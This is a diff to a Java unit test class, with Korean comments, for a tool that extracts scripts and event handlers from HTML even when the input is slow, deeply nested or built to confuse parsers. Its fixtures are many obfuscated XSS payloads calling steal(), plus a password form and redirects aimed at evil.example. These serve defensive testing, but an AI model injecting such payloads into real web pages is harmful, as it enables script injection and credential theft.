@@ -4,6 +4,7 @@ import static org.assertj.core.api.Assertions.assertThat;
 import static org.junit.jupiter.api.Assertions.assertTimeoutPreemptively;
 
 import java.time.Duration;
+import java.util.ArrayList;
 import java.util.List;
 import org.junit.jupiter.api.Test;
 
@@ -564,19 +565,214 @@ class ScriptDigestTest {
     assertThat(srcdoc.text()).contains("(srcdoc) <applet> onclick=go()");
   }
 
-  /** select 가 수없이 겹쳐도 느려지지 않는다 — 상한을 넘으면 코드는 싣고 「일부를 싣지 못함」으로 알린다(WP-3510 리뷰). */
-  @Test
-  void build_whenTooManySelects_staysFastAndMarksCut() {
-    String many = "<select>".repeat(300_000);
-    ScriptDigest.Result r =
-        assertTimeoutPreemptively(
-            Duration.ofSeconds(20), () -> ScriptDigest.build(many + "<img src=x onerror=steal()>"));
-    assertCut(r);
-    assertThat(r.text()).contains("- <img> onerror=steal()");
+  private static final String STEAL_ITEM = "- <img> onerror=steal()";
 
-    // 상한 안에서 겹친 select 가 큰 문서를 감싸도
-    String wide = "<select>".repeat(ScriptDigest.MAX_SELECT_TAGS) + "<b>a</b>".repeat(200_000);
-    assertTimeoutPreemptively(Duration.ofSeconds(20), () -> ScriptDigest.build(wide));
+  /** 쓸 시간이 없는 요지 — 서버 속도와 상관없이 늘 시간을 넘긴다. */
+  private static String buildOutOfTime(String... htmls) {
+    return ScriptDigest.build(List.of(htmls), Duration.ZERO).text();
+  }
+
+  /**
+   * 느리게 읽히는 문서도 끝나고 코드를 싣는다(WP-3510 리뷰) — 막지 않으면 저마다 수십 초에서 수 분이 걸린다. 시간 안에 다 읽었는지는 서버 속도에 달려 있어
+   * 표시는 보지 않는다.
+   */
+  @Test
+  void build_whenSlowToRead_finishesWithCode() {
+    StringBuilder bodies = new StringBuilder();
+    for (int i = 0; i < 60_000; i++) bodies.append("<body a").append(i).append("=x>");
+    StringBuilder frames = new StringBuilder();
+    for (int i = 0; i < 20; i++) frames.append(srcdoc(i + "<div>".repeat(20_000)));
+    List<String> slow =
+        new ArrayList<>(List.of("<div>".repeat(200_000), bodies.toString(), frames.toString()));
+    for (String tag :
+        List.of(
+            "<select>",
+            "<object>",
+            "<table><tr><td>",
+            "<template><td>",
+            "<p><template><b>",
+            "<noscript><applet>",
+            "<name>",
+            // 겹친 script·noscript 마다 안쪽 글자를 모두 모으면 크기까지 제곱으로 는다
+            "<math><script>a",
+            "<math><script><!--a-->",
+            "<svg><noscript><!--a-->")) {
+      slow.add(tag.repeat(2_400_000 / tag.length()));
+    }
+    slow.add("<math>" + "<script>a".repeat(50_000));
+    for (String html : slow) {
+      List<String> htmls = List.of(html + "<img src=x onerror=steal()>");
+      var r =
+          assertTimeoutPreemptively(
+              Duration.ofSeconds(40), () -> ScriptDigest.build(htmls, Duration.ofSeconds(2)));
+      assertThat(r.text()).as(html.substring(0, 40)).contains("steal()");
+    }
+  }
+
+  /** 겹친 script 는 저마다 자기 글자만 싣는다 — 안쪽 것은 제 줄에 한 번만. */
+  @Test
+  void build_whenNestedMathScripts_includesOwnTextOnce() {
+    var r = ScriptDigest.build("<math><script>a()<script>b()<script>c()");
+    assertThat(section(r.text(), "[스크립트]")).contains("- a()\n- b()\n- c()");
+    assertThat(r.truncated()).isFalse();
+  }
+
+  /** 속성마다 태그 이름이 되풀이 실려도 모으는 크기는 원문의 몇 배를 넘지 않는다 — 넘으면 알리고, 다른 섹션은 그대로 싣는다. */
+  @Test
+  void build_whenCollectedTextExplodes_marksCut() {
+    StringBuilder html = new StringBuilder();
+    for (int i = 0; i < 100_000; i++) {
+      if (i % 200 == 0) html.append(i == 0 ? "" : ">").append("<b").append("b".repeat(100));
+      html.append(" on").append(i).append("=x");
+    }
+    var r = ScriptDigest.build(html + "><script>steal()</script>");
+    assertThat(r.text()).startsWith(ScriptDigest.CUT_MARKER).contains("- steal()");
+  }
+
+  /** 시간을 다 써도 코드는 싣고 알린다 — 느린 블록 여럿을 앞에 두어 뒤의 코드를 요지에서 빼지 못하게(WP-3510 리뷰). */
+  @Test
+  void build_whenOutOfTime_stillIncludesCode() {
+    String slow = "<div>".repeat(1_000);
+    for (String code :
+        List.of(
+            "<script>steal()</script>",
+            "<img src=x onerror=steal()>",
+            "<IMG SRC=x\nonerror = \"steal()\">",
+            "<a href=\"java\nscript:steal()\">x</a>",
+            "<a href=&#106;avascript:steal()>x</a>",
+            "<iframe src='data:text/html,<script>steal()</script>'></iframe>",
+            srcdoc("<script>steal()</script>"),
+            srcdoc(srcdoc("<img src=x onerror=steal()>")),
+            "<img src=x onerror=1<2&&steal()>",
+            "<a href=javascript:1<2&&steal()>x</a>",
+            // 글자 속 = 뒤에 붙은 태그
+            "x=<svg/onload=steal()>",
+            "x = <a/href=javascript:steal()>",
+            // 태그 밖의 따옴표가 뒤의 태그를 값으로 삼켜도
+            "<style>a=\"</style><img src=x onerror=steal()>",
+            "<style>onx=\"</style><script>steal()</script>",
+            // 스크립트 안의 주석은 닫는 태그 하나를 삼킨다
+            "<script><!--<script></script>steal()</script>",
+            "<script><!--<script></script>steal()<script></script></script>")) {
+      assertThat(buildOutOfTime(slow, slow, code))
+          .as(code)
+          .startsWith(ScriptDigest.CUT_MARKER)
+          .contains("steal()");
+    }
+    assertThat(buildOutOfTime("<img src=x onerror=steal()>")).contains(STEAL_ITEM);
+    // 코드 말고도 판단에 쓰는 것은 싣는다 — 값 안의 태그 모양이 태그 이름을 흐려도
+    assertThat(
+            buildOutOfTime(
+                "<form action=https://evil.example/a><input type=password name=pw></form>"
+                    + "<iframe title='<b' src='https://evil.example/f'></iframe>"
+                    + "<iframe title='<b' src='data:image/svg+xml;base64,PHN2Zz4='></iframe>"
+                    + "<meta http-equiv=refresh content='0;url=https://evil.example/m'>"))
+        .contains("action=https://evil.example/a", "type=password", "https://evil.example/f")
+        .contains("https://evil.example/m", "src=data:image/svg+xml;base64,PHN2Zz4=");
+    // 한 문서 안에서 느린 srcdoc 여럿 뒤에 둔 코드
+    assertThat(buildOutOfTime(srcdoc(slow).repeat(3) + srcdoc("<script>steal()</script>")))
+        .contains("steal()");
+  }
+
+  /** 가볍게 훑는 시간은 길이에 비례한다 — 닫히지 않은 따옴표·태그·긴 이름을 수없이 두어도. */
+  @Test
+  void build_whenOutOfTime_scansInLinearTime() {
+    for (String piece :
+        List.of(
+            "a",
+            " ",
+            "=",
+            "a=",
+            "a=<",
+            "a=<a/",
+            "a=data:<",
+            "ona=<",
+            "a=\"",
+            "a='\"",
+            "on",
+            "onx=\"",
+            "<script",
+            "<a ",
+            "&lt;",
+            "<!--")) {
+      String html = piece.repeat(5_000_000 / piece.length());
+      assertTimeoutPreemptively(
+          Duration.ofSeconds(20), () -> buildOutOfTime(html), () -> "느림: " + piece);
+    }
+  }
+
+  /** 돌지 않는 noscript 안의 문서가 잘못 읽힐 수 있어도 알리지 않는다 — 밖에 같은 문서가 있으면 알린다(WP-3510 리뷰). */
+  @Test
+  void build_whenMisreadOnlyInNoscript_doesNotMarkCut() {
+    String object = "<object><name>a</name></object>";
+    assertThat(
+            ScriptDigest.build("<noscript>" + object + "</noscript><p onclick=go()>").truncated())
+        .isFalse();
+    String frame = srcdoc(object);
+    assertThat(ScriptDigest.build("<noscript>" + frame + "</noscript>").truncated()).isFalse();
+    assertThat(ScriptDigest.build("<noscript>" + frame + "</noscript>" + frame).truncated())
+        .isTrue();
+  }
+
+  /** {@code <frameset>} 앞의 스크립트는 이미 돈 뒤에 body 와 함께 버려진다 — 버려지기 전 것도 싣는다(WP-3510 리뷰). */
+  @Test
+  void build_whenFrameset_includesScriptBefore() {
+    String frameset = "<frameset cols=50%><frame src=javascript:frame()></frameset>";
+    for (String before :
+        List.of(
+            "<script>steal()</script>",
+            "<div><script>steal()</script></div>",
+            "<select><div><script>steal()</script></div></select>",
+            "<select><style></select><script>steal()</script></style><title></select><script>steal()</script>")) {
+      var r = ScriptDigest.build(before + frameset);
+      assertThat(r.text()).as(before).contains("- steal()");
+    }
+    var plain = ScriptDigest.build("<head><title>a</title></head>" + frameset);
+    assertThat(plain.text()).contains("javascript:frame()");
+    assertThat(plain.truncated()).isFalse();
+  }
+
+  /** 드롭다운과 표가 수만 개라도 겹치지 않았으면 표시를 두지 않는다 — 큰 보고서가 늘 경고로 끝나지 않게(WP-3510 리뷰). */
+  @Test
+  void build_whenManyClosedSelectsAndTables_doesNotMarkCut() {
+    String row =
+        "<select><option>a</option></select><table><tr><td onclick=go()>a</td></tr></table>";
+    assertThat(ScriptDigest.build(row.repeat(30_000)).truncated()).isFalse();
+  }
+
+  /** 깊이 겹친 문서도 끝까지 브라우저처럼 읽는다(WP-3510 리뷰) — jsoup 은 기본으로 512 겹에서 안쪽을 닫아 뒤의 코드를 주석으로 읽는다. */
+  @Test
+  void build_whenDeeplyNested_includesHiddenCode() {
+    String hidden = "<svg><desc><p></p><title><!--</title><img src=x onerror=steal()>-->";
+    for (int depth : new int[] {500, 505, 506, 507, 508, 509, 510, 511, 512, 1_020, 5_000}) {
+      for (String outer : List.of("", "<table><tr>")) {
+        var r = ScriptDigest.build(outer + "<div>".repeat(depth) + hidden);
+        assertThat(r.text()).as(outer + depth).contains("- <img> onerror=steal()");
+        assertThat(r.truncated()).as(outer + depth).isFalse();
+      }
+    }
+  }
+
+  /**
+   * {@code <name>} 이 applet·marquee·object·select 밖에 있으면 표시를 두지 않는다 — XML 데이터와 드롭다운이 든 평범한
+   * 문서(WP-3510 리뷰).
+   */
+  @Test
+  void build_whenNameOutsideSelect_doesNotMarkCut() {
+    for (String html :
+        List.of(
+            "<xml><person><name>Kim</name></person></xml><select><option>a</select>",
+            "<select><option>a</select><xml><person><name>Kim</name></person></xml>",
+            "<name><select><option>a</select></name>")) {
+      assertThat(ScriptDigest.build(html).truncated()).as(html).isFalse();
+    }
+  }
+
+  /** 뒤에 어떤 글자가 와도 이미 쓰인 이름은 대신 이름으로 쓰지 않는다 — 원문에 없는 글자를 요지에 싣지 않게(WP-3510 리뷰). */
+  @Test
+  void build_whenAliasTextFollowedByQuote_keepsSourceText() {
+    var r = ScriptDigest.build("<select></select><b onclick=\"go(x<applet\">");
+    assertThat(r.text()).contains("onclick=go(x<applet").doesNotContain("go(x<select");
   }
 
   /** 브라우저와 다르게 읽힐 수 있다고 알려진 꼴은 빠졌을 수 있다고 알린다 — 무작위 대조에서 코드가 빠지던 꼴이다(WP-3510 리뷰). */
